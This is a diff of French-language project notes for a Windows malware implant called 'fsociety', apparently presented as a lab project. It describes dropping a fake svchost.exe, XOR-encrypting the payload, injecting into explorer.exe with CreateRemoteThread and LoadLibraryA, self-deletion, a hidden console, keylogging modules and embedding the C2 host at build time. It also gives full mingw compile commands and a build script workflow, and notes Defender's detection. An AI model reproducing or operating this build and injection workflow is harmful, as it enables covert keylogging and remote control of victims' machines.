@@ -13,7 +13,7 @@
 - `fsociety.exe`+`fsociety.enc` même dossier, **admin lab**, `.\fsociety.exe`.
 - `fsociety.enc` = **XOR `0x5A` `fsociety.dll`**, `encrypt.py`. 
 - crée `%LOCALAPPDATA%\Microsoft\Windows\WebCache\svchost.exe` (**copie `fsociety.exe` non signée**) + `svchost.dll`, lance cache, **`CreateRemoteThread`+`LoadLibraryA` -> `explorer.exe`**, **auto-suppression `fsociety.exe`+`.enc`**, `hide_console`. 
-- C2 configuré via **`.env`** (`C2_HOST`/`C2_PORT`) ou `config.dat` ; **aucune IP en dur** ; C2 **clair**. 
+- C2 **embarqué au build** depuis **`.env`** (`scripts/build_payload.sh`, non déployé) ; surcharge runtime possible via `.env`/`config.dat` ; **aucune IP dans les sources** ; C2 **clair**. 
 - Defender a flaggé `WebCache\svchost.exe` `Trojan:Win32/Bearfoos.A!ml`; `SVC_PERSIST_MIN` ne supprime pas ça.
 
 ## Persistance
@@ -26,11 +26,11 @@
 ## Build
 ```bash
 make -C server; make -C controller
-x86_64-w64-mingw32-gcc -m64 -shared -DBUILD_DLL -o fsociety.dll implant/src/main.c implant/src/modules/keylog/keylog.c implant/src/modules/fivenine/fivenine.c implant/src/modules/config/config.c implant/src/modules/injection/injection.c implant/src/modules/whiterose/whiterose.c -Iimplant/include -Iimplant/src -Iimplant/src/modules/fivenine -Iimplant/src/modules/keylog -Iimplant/src/modules/config -Iimplant/src/modules/injection -Iimplant/src/modules/whiterose -lws2_32 -ladvapi32 -luser32 -lshell32 -lntdll
-x86_64-w64-mingw32-gcc -m64 -mwindows -o fsociety.exe ...same...   # sans -DBUILD_DLL
-python3 encrypt.py
+cp .env.example .env        # une fois ; C2_HOST = IP de l'hôte
+./scripts/build_payload.sh  # lit .env, embarque -DFS_C2_HOST/-DFS_C2_PORT,
+                            # build DLL + EXE + fsociety.enc
 ```
-Artefacts **non commités** ; root `fsociety.*` rebuildés localement ; servi par `python3 -m http.server 8000`. C2 `server/fsociety-server`.
+Manuel équivalent : `x86_64-w64-mingw32-gcc ... -DFS_C2_HOST='"IP"' -DFS_C2_PORT=4444 ...` (DLL avec `-DBUILD_DLL`, EXE avec `-mwindows`), puis `python3 encrypt.py`. **Aucune IP dans les sources** ; `.env` reste sur la machine de build (non déployé). Runtime : `.env`/`config.dat` à côté de la DLL ou `%APPDATA%` peut surcharger. Artefacts **non commités** ; root `fsociety.*` rebuildés localement ; servi par `python3 -m http.server 8000`. C2 `server/fsociety-server`.
 
 ## Tests / docs
 - `python3 scripts/c2_restart_test.py` **9/9**, `scripts/sim_agent.py`. 
